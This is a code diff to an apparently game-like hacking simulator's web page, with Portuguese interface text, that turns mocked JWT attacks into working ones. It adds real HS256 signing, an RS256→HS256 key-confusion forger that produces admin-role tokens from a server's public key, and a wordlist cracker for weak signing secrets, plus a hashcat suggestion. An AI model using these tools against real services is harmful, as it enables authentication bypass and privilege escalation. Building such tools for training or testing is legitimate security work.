@@ -4790,8 +4790,10 @@ marines!</textarea>
             <button onclick="jwtOp('decode')" style="flex:1;background:#2a1a00;border:1px solid #f0a000;color:#f0a000;padding:6px;font-family:monospace;cursor:pointer;border-radius:4px;font-size:.8em">🔍 Decode</button>
             <button onclick="jwtOp('none')" style="flex:1;background:#2a0000;border:1px solid #e06c75;color:#e06c75;padding:6px;font-family:monospace;cursor:pointer;border-radius:4px;font-size:.8em">none Alg</button>
             <button onclick="jwtOp('rs2hs')" style="flex:1;background:#1a001a;border:1px solid #c678dd;color:#c678dd;padding:6px;font-family:monospace;cursor:pointer;border-radius:4px;font-size:.8em">RS→HS256</button>
-            <button onclick="jwtOp('forge')" style="flex:1;background:#1a2a00;border:1px solid #98c379;color:#98c379;padding:6px;font-family:monospace;cursor:pointer;border-radius:4px;font-size:.8em">🔨 Forge Admin</button>
+            <button onclick="jwtOp('forge')" style="flex:1;background:#1a2a00;border:1px solid #98c379;color:#98c379;padding:6px;font-family:monospace;cursor:pointer;border-radius:4px;font-size:.8em">🔨 Crack+Forge</button>
           </div>
+          <input id="jwt-secret" value="secret" placeholder="segredo HS256 (assinar/crackear) ou pubkey PEM (RS→HS)" style="width:100%;background:#1e2030;border:1px solid #3c3c5c;color:#abb2bf;padding:6px 8px;font-family:monospace;border-radius:4px;box-sizing:border-box;margin-top:6px">
+          <button onclick="jwtOp('sign')" style="width:100%;margin-top:6px;background:#001a2a;border:1px solid #61afef;color:#61afef;padding:6px;font-family:monospace;cursor:pointer;border-radius:4px;font-size:.8em">✍ Assinar HS256 (real)</button>
         </div>
         <div>
           <h3 style="color:#e06c75;margin-bottom:8px">💉 SSRF / XXE / SSTI</h3>
@@ -11367,6 +11369,14 @@ function evilwinrmRun() {
 // ============================================================
 // WEB SUITE II — JWT, SSRF/XXE/SSTI, ffuf, GraphQL
 // ============================================================
+function _b64url(str){ return btoa(str).replace(/\+/g,'-').replace(/\//g,'_').replace(/=+$/,''); }
+function _b64urlBytes(bytes){ var s=''; for(var i=0;i<bytes.length;i++) s+=String.fromCharCode(bytes[i]); return btoa(s).replace(/\+/g,'-').replace(/\//g,'_').replace(/=+$/,''); }
+async function _hs256(data, secret){
+  var enc = new TextEncoder();
+  var key = await crypto.subtle.importKey('raw', enc.encode(secret), {name:'HMAC', hash:'SHA-256'}, false, ['sign']);
+  var sig = new Uint8Array(await crypto.subtle.sign('HMAC', key, enc.encode(data)));
+  return _b64urlBytes(sig);
+}
 async function jwtOp(op) {
   var token = document.getElementById('jwt-token').value.trim();
   var out = document.getElementById('web2-output');
@@ -11394,24 +11404,52 @@ async function jwtOp(op) {
       document.getElementById('jwt-token').value = forged;
       WIKI_DB.logs.push({ts:Date.now(),tool:'jwt_tool',event:'none_attack'});
     } catch(e) { out.innerHTML = '<span class="t-err">' + e.message + '</span>'; }
+  } else if (op === 'sign') {
+    var secret = document.getElementById('jwt-secret').value || '';
+    try {
+      var hdrS, pldS;
+      try { hdrS = JSON.parse(atob(parts[0].replace(/-/g,'+').replace(/_/g,'/'))); } catch(e){ hdrS = {typ:'JWT'}; }
+      try { pldS = JSON.parse(atob(parts[1].replace(/-/g,'+').replace(/_/g,'/'))); } catch(e){ pldS = {sub:'user'}; }
+      hdrS.alg = 'HS256'; hdrS.typ = 'JWT';
+      var hS = _b64url(JSON.stringify(hdrS)), pS = _b64url(JSON.stringify(pldS));
+      var sigS = await _hs256(hS + '.' + pS, secret);
+      var tokS = hS + '.' + pS + '.' + sigS;
+      out.innerHTML = '<span class="t-warn">JWT assinado (HS256 real, HMAC-SHA256):</span>\n\n<span class="t-ok">' + tokS + '</span>\n\n<span class="t-dim">secret: "' + String(secret).replace(/&/g,'&amp;').replace(/</g,'&lt;') + '"</span>\n';
+      document.getElementById('jwt-token').value = tokS;
+    } catch(e){ out.innerHTML = '<span class="t-err">' + e.message + '</span>'; }
   } else if (op === 'rs2hs') {
-    out.innerHTML = '<span class="t-err">RS256 → HS256 Confusion Attack:</span>\n\n';
-    out.innerHTML += '<span class="t-warn">1. Server pubkey RSA leaked from /api/pubkey\n2. Attacker uses pubkey as HMAC secret\n3. Server verifies HS256 with pubkey (confused!)</span>\n\n';
-    out.innerHTML += '<span class="t-ok">Forged Token (HS256 + RSA pubkey as secret):\n</span><span style="color:#abb2bf">eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJNT1RIRVJfQURNSU4iLCJyb2xlIjoiYWRtaW4ifQ.FORGED_SIG</span>\n';
+    var pub = document.getElementById('jwt-secret').value || '';
+    var hdrR = {alg:'HS256', typ:'JWT'}, pldR;
+    try { pldR = JSON.parse(atob(parts[1].replace(/-/g,'+').replace(/_/g,'/'))); } catch(e){ pldR = {sub:'user'}; }
+    pldR.role = 'admin';
+    var hR = _b64url(JSON.stringify(hdrR)), pR = _b64url(JSON.stringify(pldR));
+    var sigR = await _hs256(hR + '.' + pR, pub);
+    var tokR = hR + '.' + pR + '.' + sigR;
+    out.innerHTML = '<span class="t-warn">RS256 → HS256 confusion — assina HS256 usando a chave pública como segredo HMAC:</span>\n\n';
+    out.innerHTML += '<span class="t-dim">cole a pubkey PEM do servidor no campo "segredo" (exatamente como o servidor a expõe)</span>\n\n';
+    out.innerHTML += '<span class="t-ok">' + tokR + '</span>\n';
+    document.getElementById('jwt-token').value = tokR;
   } else if (op === 'forge') {
-    out.innerHTML = '<span class="t-err">Forging admin JWT (weak secret bruteforce):</span>\n';
-    var secrets = ['secret','password','jwt_secret','almayer','ares_key'];
+    if (parts.length < 3 || !parts[2]) { out.innerHTML = '<span class="t-err">Cole um JWT HS256 completo (3 partes) para crackear o segredo.</span>'; return; }
+    var wl = ['secret','password','123456','jwt_secret','almayer','ares_key','your-256-bit-secret','changeme','admin','key','token','s3cr3t','qwerty','letmein','root','test','hmac','jwtkey','supersecret','0000','1234','secretkey','private','pass'];
+    out.innerHTML = '<span class="t-warn">Crackeando segredo HS256 (dicionário real sobre a assinatura)...</span>\n';
+    var signingInput = parts[0] + '.' + parts[1];
     var found = null;
-    for (var s = 0; s < secrets.length; s++) {
-      out.innerHTML += '<span class="t-dim">Trying: ' + secrets[s] + '...</span>\n';
-      if (secrets[s] === 'secret' || secrets[s] === 'almayer') { found = secrets[s]; break; }
+    for (var s = 0; s < wl.length; s++) {
+      var sg = await _hs256(signingInput, wl[s]);
+      if (sg === parts[2]) { found = wl[s]; break; }
     }
-    if (found) {
-      var newPayload = btoa(JSON.stringify({sub:'MOTHER_ADMIN',role:'admin',iat:Math.floor(Date.now()/1000)})).replace(/=/g,'');
-      out.innerHTML += '<span class="t-ok">\n✓ Secret found: "' + found + '"\nForged: eyJhbGciOiJIUzI1NiJ9.' + newPayload + '.SIGNED</span>\n';
-      aresUnlocked = true;
-      out.innerHTML += '<span class="t-err">[!] ARES desbloqueado via JWT forgery!</span>\n';
-    }
+    if (!found) { out.innerHTML += '<span class="t-err">[-] Segredo não encontrado na wordlist (' + wl.length + '). Para listas grandes use: hashcat -m 16500 token.txt rockyou.txt</span>\n'; return; }
+    out.innerHTML += '<span class="t-ok">[+] Segredo encontrado: "' + found + '"</span>\n\n';
+    var pldF; try { pldF = JSON.parse(atob(parts[1].replace(/-/g,'+').replace(/_/g,'/'))); } catch(e){ pldF = {}; }
+    pldF.role = 'admin'; pldF.sub = 'MOTHER_ADMIN';
+    var hF = _b64url('{"alg":"HS256","typ":"JWT"}'), pF = _b64url(JSON.stringify(pldF));
+    var sigF = await _hs256(hF + '.' + pF, found);
+    var forged = hF + '.' + pF + '.' + sigF;
+    out.innerHTML += '<span class="t-ok">Token admin forjado (assinado de verdade com o segredo quebrado):\n' + forged + '</span>\n';
+    document.getElementById('jwt-token').value = forged;
+    aresUnlocked = true;
+    WIKI_DB.logs.push({ts:Date.now(),tool:'jwt_tool',event:'real_crack:'+found});
   }
 }
 // Emissor genérico de payloads: lista real, copiável e baixável (sem respostas fabricadas).
